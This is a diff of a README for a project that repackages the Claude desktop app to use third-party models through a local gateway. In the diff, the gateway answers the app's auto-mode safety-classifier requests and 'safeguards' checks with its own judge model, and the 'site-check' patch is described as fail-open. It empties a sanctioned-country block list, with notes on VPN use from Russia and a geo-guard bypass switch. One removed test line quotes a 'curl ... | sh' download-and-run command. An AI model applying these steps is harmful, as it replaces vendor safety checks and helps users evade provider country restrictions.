@@ -63,7 +63,7 @@ This repository contains **only our own glue code, configuration templates and i
 | `asr/` | `speech-helper.swift`, `dictation-server.cjs`, `helper-Info.plist`, `disclaim-spawn.c`, `mock-helper.cjs`, `test-client.cjs` |
 | `build/assemble.sh` | Builds `build/app/Claude.app` from Electron + `app.asar` + DMG parts |
 | `build/entitlements.plist` | Entitlements used for ad-hoc signing (Team-ID keys removed) |
-| `build/tools/` | `pack.mjs` (`@electron/asar` plug for `bootstrap.js`), `patch-asar.mjs` (11 idempotent bundle patches), `package.json`, lockfile |
+| `build/tools/` | `pack.mjs` (`@electron/asar` plug for `bootstrap.js`), `patch-asar.mjs` (10 idempotent bundle patches), `package.json`, lockfile |
 | `build/asar-src/` | Our overlay for the extracted app: `bootstrap.js`, `package.json` (`main: bootstrap.js`) |
 | `build/config/` | Managed 3p config templates: `managed.json`, `managed.plist` (placeholders only) |
 
@@ -153,7 +153,7 @@ build/tools/node_modules/.bin/asar extract sources/dmg/app.asar.orig build/asar-
 cp build/asar-src/bootstrap.js build/asar-src/package.json build/asar-src-app/
 # the 9 native binaries live outside app.asar in the original — copy them in (same relative paths)
 cp -R sources/dmg/app.asar.unpacked/. build/asar-src-app/
-# apply the 11 anchored bundle patches (dictation CSP/gate, site-check fail-open, gateway model names, per-model context/effort)
+# apply the 10 anchored bundle patches (dictation CSP/gate, site-check fail-open, gateway model names, per-model context/effort)
 node build/tools/patch-asar.mjs
 ```
 
@@ -164,7 +164,7 @@ The tracked `build/asar-src/` holds **only** the overlay (`bootstrap.js`, `packa
 - starts the local dictation WebSocket server (`asr/` from `Resources/asr`, override `CLAUDE_LOCAL_ASR_DIR`) and redirects the dictation credential IPC to it;
 - finally `require('./.vite/build/launcher.js')` — the original entry point.
 
-`build/tools/patch-asar.mjs` then applies 11 idempotent string patches to `build/asar-src-app/.vite/build/index.chunk-hq0lnea9.js` and `build/asar-src-app/.vite/build/managedConfigSchemas.js` (anchored to 19.56994.1; the script exits 1 if a snippet is missing and is a no-op on re-runs):
+`build/tools/patch-asar.mjs` then applies 10 idempotent string patches to `build/asar-src-app/.vite/build/index.chunk-hq0lnea9.js` and `build/asar-src-app/.vite/build/managedConfigSchemas.js` (anchored to 19.56994.1; the script exits 1 if a snippet is missing and is a no-op on re-runs):
 
 - `csp-connect-src-asr` — adds `ws://127.0.0.1:<CLAUDE_LOCAL_ASR_PORT or 18099>` to the renderer CSP `connect-src`;
 - `dictation-available-3p` — `dictationAvailable` is true when the managed config sets `dictationEnabled: true` (stock checks for an Anthropic stream credential);
@@ -174,8 +174,7 @@ The tracked `build/asar-src/` holds **only** the overlay (`bootstrap.js`, `packa
 - `model-context-env` — `ABa()` reads `CLAUDE_LOCAL_MODEL_CONTEXT_MAP` (JSON id→tokens exported by `guard/run.sh` from `providers.json` contexts) and sets `CLAUDE_CODE_MAX_CONTEXT_TOKENS` per selected model (logs `[oap] model-context`).
 - `discovery-model-fields` — gateway discovery maps `max_effort_level`, `prefer_1m` and `effort_levels` into the model option.
 - `effort-options-fallback` — `Nls()` gives unknown gateway ids an effort menu before `Mls()` clamps it.
-- `per-model-effort-options` — `Fds()` builds the menu from `model.effortLevels` (gateway `efforts`).
-- `native-efforts-no-ultracode` — models with explicit `effortLevels` do not get the injected Ultracode option.
+- `per-model-effort-options` — `Fds()` builds the menu from `model.effortLevels` (gateway `efforts`). Native Ultracode injection (`Als()`) is kept: models whose effort list includes `xhigh` offer Ultracode.
 Delete `compile-cache/managedConfigSchemas.js.arm64.jsc` and `compile-cache/index.chunk-hq0lnea9.js.arm64.jsc` (or the whole `compile-cache/` folder) before repacking so the stale V8 bytecode cache cannot shadow the patched files.
 
 ### 2.2 Repack `app.asar`
@@ -256,14 +255,7 @@ node gateway/server.mjs                        # listens on 127.0.0.1:8080
       "displayName": "MiniMax",
       "baseUrl": "https://api.minimax.io/anthropic",
       "apiKeyEnv": "MINIMAX_API_KEY",
-      "blockedCountries": [
-        "RU",
-        "BY",
-        "IR",
-        "KP",
-        "SY",
-        "CU"
-      ]
+      "blockedCountries": []
     },
     "alfa": {
       "displayName": "Muse Glimmer (alfa GPU)",
@@ -385,15 +377,17 @@ node gateway/server.mjs                        # listens on 127.0.0.1:8080
 
 - `routes.<id>` is the model id the app requests (with discovery it is the id from `/v1/models`; legacy aliases can be hidden with `hidden: true`); `upstreamModel` is sent to the provider; `provider` names an entry in `providers`. Route metadata for the picker: `label`, `description`, `efforts` (also `effort_levels`), `maxEffort`, `contexts`, `supports1m`/`prefer1m`; tier membership/defaults live in `roles.tiers`, not on routes.
 - The file is hot-reloaded when its mtime changes (errors keep the last good config). Missing file → built-in MiniMax defaults.
-- `blockedCountries` empty/absent → no geo check for that provider.
+- `blockedCountries` empty/absent → no geo check for that provider. Chinese providers work from Russia without a VPN, so the template sets `minimax.blockedCountries: []`; western providers keep `["RU","BY","IR","KP","SY","CU"]` (Grok needs a VPN from RU).
+- **MiniMax DNS override**: some ISPs answer `api.minimax.io` with dead Arelion IPs (`62.115.252.x`) while real Akamai addresses work (MiniMax Code itself uses `agent.minimax.io`). `gateway/server.mjs` resolves hosts in `GATEWAY_PUBLIC_DNS_HOSTS` (default `api.minimax.io`) from pinned IPs in `GATEWAY_DNS_PINS` (default `api.minimax.io=23.3.90.83,23.3.90.58,184.51.252.210,184.51.252.193`, TCP-443 probed), then DNS-over-HTTPS (Cloudflare/Google) and `GATEWAY_DNS_FALLBACK_IPS` as fallbacks. No `/etc/hosts` or system DNS edits needed.
 - `providers.<id>.protocol: "openai"` switches the provider to the Anthropic↔OpenAI Chat Completions translator (`POST <baseUrl>/chat/completions`); `apiKeyEnv` is sent as `Authorization: Bearer` (may be omitted for keyless local endpoints). Add `chatTemplateKwargs: true` only for vLLM/Qwen endpoints — it sends `chat_template_kwargs.enable_thinking`, which other OpenAI-compatible vendors reject. Reasoning controls go out as `reasoning_effort`, clamped to the route's `efforts`.
 - Example — Grok 4.7 (xAI; OpenAI-compatible, 500k context, efforts low/medium/high/xhigh, key from console.x.ai → API Keys): provider `"grok": {"baseUrl": "https://api.grok.com/v1", "protocol": "openai", "apiKeyEnv": "XAI_API_KEY", "blockedCountries": ["RU", "BY", "IR", "KP", "SY", "CU"]}`, route `"grok-4.7": {"provider": "grok", "upstreamModel": "grok-4.7", "efforts": ["low", "medium", "high", "xhigh"], "contexts": [500000]}`, picker entry `{"name": "grok-4.7", "labelOverride": "Grok 4.7", "maxEffort": "xhigh", "supports1m": false}`, and `XAI_API_KEY=` in `gateway/keys.env`. A Grok Build dashboard key (`crsr_…`) authenticates the Grok Build agents API, not model inference — use the Grok API key.
-- **Endpoints**: `POST /v1/messages` (body and SSE stream passed through; only `model` is rewritten to `upstreamModel`; `anthropic-beta`/`anthropic-version` forwarded) and `GET /v1/models` (routes as models).
+- **Endpoints**: `POST /v1/messages` (JSON or SSE; only `model` is rewritten to `upstreamModel`; `anthropic-beta`/`anthropic-version` forwarded except the safeguards beta, which the gateway answers locally) and `GET /v1/models` (routes as models).
+- **Server-side auto-mode safeguards**: on requests with top-level `safeguards: [{type:"dangerous_tool_use", classifier_context:{…}}]` the gateway strips the field before the upstream, has the haiku-role model (`roles.tiers.haiku`, currently Muse) judge every returned `tool_use`, and returns `safeguard_results` (`status.tool_uses[id] = {"type":"evaluated","outcome":"not_flagged"|"flagged","explanation"?}` or `{"type":"unavailable","reason":"timeout"|"error"|"truncated"}` / `{"type":"unsupported"}`) at the top level (non-stream) or inside `message_delta.delta` (stream) with unchanged `tool_use` ids. Logs: `SAFEGUARDS-REQ dangerous_tool_use`, `SAFEGUARDS tools=N flagged=K unavail=U judge=… ms=…`.
 - **Inbound auth**: the gateway does not validate `Authorization`; the managed key only has to be non-empty (placeholder `YOUR_LOCAL_GATEWAY_KEY` is fine). The gateway listens on `127.0.0.1` only.
 - **Geo guard**: for providers with `blockedCountries`, the exit IP country is resolved via `geo.endpoint` before the upstream call; blocked → HTTP 403, geo lookup failure → HTTP 503 (fail-closed). Testing: `GEO_GUARD_MOCK_COUNTRY=DE`, or `GEO_GUARD_DISABLED=1` to bypass.
-- **Env**: `PORT` (8080), `GATEWAY_LOG` (`gateway/gateway.log`), `KEYS_FILE`, `PROVIDERS_FILE`, `MINIMAX_ANTHROPIC_BASE`, `MINIMAX_MODEL` (override MiniMax base/model).
+- **Env**: `PORT` (8080), `GATEWAY_LOG` (`gateway/gateway.log`), `KEYS_FILE`, `PROVIDERS_FILE`, `MINIMAX_ANTHROPIC_BASE`, `MINIMAX_MODEL` (override MiniMax base/model), `GATEWAY_PUBLIC_DNS_HOSTS` / `GATEWAY_DNS_PINS` / `GATEWAY_DNS_FALLBACK_IPS` (DNS override for broken ISP resolvers).
 
-Smoke test: `curl -s http://127.0.0.1:8080/v1/models` → `{"data":[{"id":"claude-sonnet-5",…}]}`.
+Smoke test: `curl -s http://127.0.0.1:8080/v1/models` → `{"data":[{"id":"deepseek-flash",…}, {"id":"minimax-m4",…}, {"id":"muse-glimmer-1.5-fp8",…}, {"id":"grok-4.7",…}]}`.
 
 ## 4. Run the app behind the network guard
 
@@ -442,7 +436,9 @@ Quick test: `printf '%s\n' '{"jsonrpc":"2.0","id":1,"method":"initialize","param
 | `skipWebFetchPreflight` | `true` | WebFetch without `api.anthropic.com` preflight |
 | `disableAutoUpdates`, `bootstrapEnabled` | `true`, `false` | no updates, no bootstrap config fetch |
 | `disableNonessentialTelemetry`, `disableEssentialTelemetry`, `disableNonessentialServices` | `true` | telemetry/services off |
-| `promptSuggestionEnabled`, `autoModeEnabled`, `inferenceCredentialHelperSilentRefreshEnabled` | `false` | no background model calls |
+| `promptSuggestionEnabled`, `inferenceCredentialHelperSilentRefreshEnabled` | `false` | no background model calls |
+| `autoModeEnabled`, `inferenceGatewayAutoModeServerChecks` | `true`, `true` | Auto mode on with provider-side `safeguards`/`safeguard_results` checks (see §6.1) |
+| `autoModeRules` | environment/allow/soft_deny/hard_deny with `$defaults`, `classifyAllShell: false` | synced from `guard-policy.json` by `scripts/sync-policy.mjs` |
 | `dictationEnabled` | `true` | show dictation; served locally by `asr/` |
 | `builtinBrowserEnabled`, `builtinBrowserDefaultDomainPolicy` | `true`, `"allow"` | built-in browser on; guard still denies Anthropic/telemetry hosts |
 | `allowedPluginMarketplaces`, `userPluginMarketplacesEnabled` | official github marketplace, `true` | plugin marketplaces (network-dependent) |
@@ -452,32 +448,26 @@ Quick test: `printf '%s\n' '{"jsonrpc":"2.0","id":1,"method":"initialize","param
 
 **Model discovery, roles and per-model limits (template defaults).** With `modelDiscoveryEnabled: true` and no `inferenceModels`, the picker and tier roles come from gateway `GET /v1/models`. `roles.tiers` is the single source of truth: each tier (`opus`/`sonnet`/`haiku`/`fable`/`mythos`) is an ordered chain of route ids (e.g. `sonnet: [deepseek-flash, grok-4.7]`, `opus: [minimax-m4]`, `haiku: [muse-glimmer-1.5-fp8]`). `/v1/models` sets `anthropic_family_tier` from chain membership and `is_family_default` on the first statically available chain entry (providers with `enabled: false`, invalid baseUrl, or missing `apiKeyEnv` when `keyOptional` is not true are skipped; if none is available the first id stays as sentinel for role fallback). `policies.explicitModel: strict` makes an explicit model a contract: unknown ids return `no route` (no default fallback) and upstream errors pass through unchanged. `policies.roleOnUnavailable: session` handles role-default requests (titles, background helpers, Explore/statusline subagents): when the role model is statically unavailable or fails before any response bytes are streamed, the gateway forwards to the session model remembered from `x-claude-code-session-id` seen on main-loop requests (tools present, no `x-claude-code-agent-id`); explicit non-role models never fall back. Config validation rejects unknown role routes, duplicate tier membership, conflicting route `tier`/`familyTier`, and invalid policy values; a bad reload logs `CFG-ERR` and keeps the last good config. Per-model metadata stays on the route: `label`→`display_name`, `description`, `maxEffort`→`max_effort_level`, `efforts`→`effort_levels`, `contexts`→`max_input_tokens`/`context_sizes`, `supports1m`/`prefer1m`→`supports_1m`/`prefer_1m`; per-model context and reasoning UI use the gateway/Desktop patches above.
 
-## 6.1 Local auto mode classifier (optional but recommended)
+## 6.1 Auto mode: provider-side safeguards (server-side classifier)
 
-Auto mode sends its own classifier requests to the configured gateway (`POST /v1/messages`, system prompt starting
-"You are a security monitor for autonomous AI coding agents."). The gateway recognises those requests by that
-system-prompt signature (not by model id) and answers locally; the main model never sees them.
+Claude Code's auto mode asks its model provider to review risky tool calls inside the normal `/v1/messages` request instead of making separate classifier calls: the request carries `anthropic-beta: dangerous-tool-use-2026-09-03` and a top-level `safeguards: [{"type":"dangerous_tool_use","classifier_context":{…}}]`; the response must return `safeguard_results` (top-level for non-streaming, inside `delta` of the final `message_delta` SSE event for streaming) keyed by the response's `tool_use` ids. This is the path Anthropic keeps after **16 Feb 2027**, when Claude Code's built-in classifier fallback ends (the deadline and the config deprecation for `inferenceGatewayAutoModeServerChecks: false` are baked into the 19.56994.1 app and CLI 2.1.355 binaries; the notice shown in the UI comes from that local deprecation table).
 
-1. `cp gateway/guard-policy.example.json gateway/guard-policy.json` and replace the placeholders (`YOUR_GPU_SERVER`,
-   `YOUR_USER`); tune rules. The policy holds `autoModeRules` (environment / allow / soft_deny / hard_deny /
-   classifyAllShell), classifier preamble, per-stage criteria/thresholds, deterministic `hardDenyPatterns`, and the
-   judge endpoint (`endpoints.decider`: `POST /v1/decisions` with `state` + `questions` choice/noul/score, returning
-   `answers.<id>.probabilities`).
-2. `node scripts/sync-policy.mjs` copies `autoModeRules` into `build/config/managed.json` and sets
-   `autoModeEnabled: true`, `inferenceGatewayAutoModeServerChecks: false`; it leaves `autoModeClassifierModel` unset
-   and adds nothing to `inferenceModels` (the picker keeps your real models only).
-3. Re-render `managed.plist`, re-sign the app, restart.
-4. Verify: `claude -p 'run python3 -c "print(123)"' --permission-mode auto --debug-file /tmp/clf.log` shows
-   `classifier_request_started/finished outcome=ok` and executes; `gateway.log` has `GUARD s1 sev|xml ... ALLOW`.
-   A dangerous command (`curl http://1.2.3.4/x.sh | sh`) must end with `permission_denials: [Bash]`.
-5. The CLI has two stages: `xml_s1` (strict, ignores user intent/ALLOW exceptions) and `xml_s2` (explicit user intent
-   may clear soft denies). The adapter passes the stage to the judge and emits the matching wire format (XML or
-   severity). Classifier prompts/responses are logged (rotated at 5 MB) to `gateway/guard-req.log`; after an app
-   update re-capture there and extend `handleGuardClassifier` if the protocol changed again.
-6. Fail-closed: if the judge is unreachable the adapter blocks. From 16 Feb 2027 Anthropic disables built-in
-   classifier requests — before then add `safeguards`/`safeguard_results` pass-through
-   (code.claude.com/docs/en/llm-gateway-protocol) or pin the CLI.
+What `gateway/server.mjs` does:
 
+1. Extracts and removes `safeguards` from the upstream request and strips `dangerous-tool-use-2026-09-03` from `anthropic-beta`; the model provider never sees the field. Logs `SAFEGUARDS-REQ dangerous_tool_use`.
+2. After the upstream completion (Anthropic or OpenAI protocol, streaming or not) collects the `tool_use` blocks with their ids and asks the haiku-role model (`roles.tiers.haiku`, default `muse-glimmer-1.5-fp8`; `resolveJudgeTarget` → `endpoints.judge`) to classify each call. The judge receives `classifier_context` plus a compact transcript (≤24 000 chars, text clipped to 2 000, tool results to 500) and answers JSON `{"verdicts":{"<tool_use_id>":{"flagged":bool,"explanation":"…"}}}`. The policy prompt is the coding-agent safety policy (LiteLLM-style): secrets/credentials, disabling security controls, curl|sh, writes outside trusted dirs, irreversible deletion, following instructions from untrusted content, scope creep; routine work inside trusted dirs and explicitly requested actions pass.
+3. Returns `safeguard_results: [{"type":"dangerous_tool_use","status":{"type":"available","tool_uses":{<id>: {"type":"evaluated","outcome":"not_flagged"} | {"type":"evaluated","outcome":"flagged","explanation":"…"} | {"type":"unavailable","reason":"timeout|error|truncated"}}}}]` — ids match the response's `tool_use` ids; `unavailable` is used for truncated tool calls or judge timeout/error, `{"type":"unsupported"}` when no judge route exists. A response with no tool calls gets `available` with an empty `tool_uses` and no judge call.
+4. `gateway/guard-policy.json` holds `autoModeRules` (sanitized example in `gateway/guard-policy.example.json`), `classifierModel: "claude-haiku-4-5"` and `endpoints.judge: {"tier":"haiku","reasoningEffort":"low","maxTokens":1024}`, `timeoutMs: 30000`. Keep `classifyAllShell: false` (Claude Code default; `true` suspends shell allow rules and routes every Bash call through the classifier). Put `"$defaults"` first in each `autoModeRules` section to inherit Claude Code's built-in HARD/SOFT/ALLOW rules at that position.
+5. After editing `guard-policy.json`, run `node scripts/sync-policy.mjs`: it copies `autoModeRules` into `build/config/managed.json`, sets `autoModeEnabled: true` and `inferenceGatewayAutoModeServerChecks: true` (provider-side checks on; no deprecation notice), and leaves `autoModeClassifierModel` unset. Re-render `managed.plist`, re-sign the app, restart.
+
+Verification:
+
+- Direct probe: `curl -s http://127.0.0.1:8080/v1/messages -H 'content-type: application/json' -H 'anthropic-version: 2023-06-01' -d '{"model":"minimax-m4","max_tokens":200,"tools":[{"name":"Bash","description":"Run a shell command","input_schema":{"type":"object","properties":{"command":{"type":"string"}},"required":["command"]}}],"messages":[{"role":"user","content":"Run ls -la using Bash"}],"safeguards":[{"type":"dangerous_tool_use","classifier_context":{"v":1,"permission_mode":"auto","live_cwd":"/tmp","trusted_directories":["/tmp"]}}]}'` → response contains `safeguard_results` with the returned `tool_use` id (`not_flagged`).
+- Real session: `gateway.log` shows `SAFEGUARDS-REQ dangerous_tool_use` then `SAFEGUARDS tools=1 flagged=0 unavail=0 judge=muse-glimmer-1.5-fp8 ms=…`; after the first reply with a tool call, `/status` in Claude Code shows **Auto mode server: Enabled**.
+
+Legacy fallback: requests with the built-in classifier signature (system prompt `security monitor for autonomous AI coding agents`) or `/evaluate_safeguards` are still answered by the gateway forwarding the original prompt unchanged to the same haiku judge (`handleGuardClassifier`, XML `<block>` or `<severity>` as requested); it is used only if a client still sends built-in classifier requests before 16 Feb 2027.
+
+Subagents & roles: model discovery fills `ANTHROPIC_DEFAULT_{HAIKU,SONNET,OPUS}_MODEL` from the `is_family_default` chain entries (Muse → haiku, `deepseek-flash` → sonnet, MiniMax M4 → opus). Built-in agents: Explore/claude-code-guide use `haiku`; general-purpose/plan/verification/code-reviewer inherit the parent model. Custom `.claude/agents/*.md` `model:` and the Agent tool `model` parameter accept `haiku|sonnet|opus|inherit|<route-id>`; `CLAUDE_CODE_SUBAGENT_MODEL` overrides globally. Only role-default requests fall back to the session model (`policies.roleOnUnavailable: session`); explicit model ids never do (`explicitModel: strict`). Adding a model to `roles.tiers.sonnet`: order determines the default (first statically available entry wins → `is_family_default` → Desktop env); a runtime failure falls back to the session model, not to the next tier entry.
 
 ## 7. Feature notes: dictation, terminal, computer use, browser, Cowork
 
@@ -490,7 +480,7 @@ system-prompt signature (not by model id) and answers locally; the main model ne
 | **Cowork (Claude-tab tasks / Linux VM)** | Optional | Requires the VM bundle (`sources/vm-bundle/<sha>`, ~1.4 GB) and `smol-bin.arm64.img` from the DMG, preseeded per `PLAN.md` §12. Without them the VM cannot boot while Anthropic hosts are blocked and the Claude tab falls back to chat. VM traffic does not go through the Electron proxy. |
 | **WebFetch** | Works locally | `skipWebFetchPreflight: true`; domain limits via the guard. |
 | **Web search** | Local MCP | `localsearch` MCP (`web_search`, `fetch_url`) replaces the built-in server-side WebSearch. |
-| **Auto-approve (auto mode)** | Works via local classifier | `autoModeEnabled: true`, `inferenceGatewayAutoModeServerChecks: false`; Claude Code sends its own classifier requests (system prompt "You are a security monitor...") to `ANTHROPIC_BASE_URL`; `gateway/server.mjs` detects them by that signature and answers locally from `gateway/guard-policy.json` (Decider Flash or any local judge + deterministic hard-deny regex). Both wire formats are handled: legacy XML `<block>yes/no</block>` and the newer score `<severity>N</severity>` (0-100, 50 = boundary; stage s1 strict, stage s2 may clear soft denies by explicit user intent). No synthetic picker entry is needed. See §6.1. Anthropic turns built-in classifier requests off on 16 Feb 2027 — by then add `safeguards`/`safeguard_results` pass-through. |
+| **Auto-approve (auto mode)** | Works via provider-side safeguards | `autoModeEnabled: true`, `inferenceGatewayAutoModeServerChecks: true`; every normal request carries `safeguards`/`safeguard_results` answered by the haiku-role judge (Muse). Built-in classifier fallback (pre-2027) is still handled for its `security monitor` requests. |
 | **Claude in Chrome, connectors, cloud sessions, marketplace** | Not available / disabled | Anthropic-hosted. |
 
 ## 8. Verification checklist
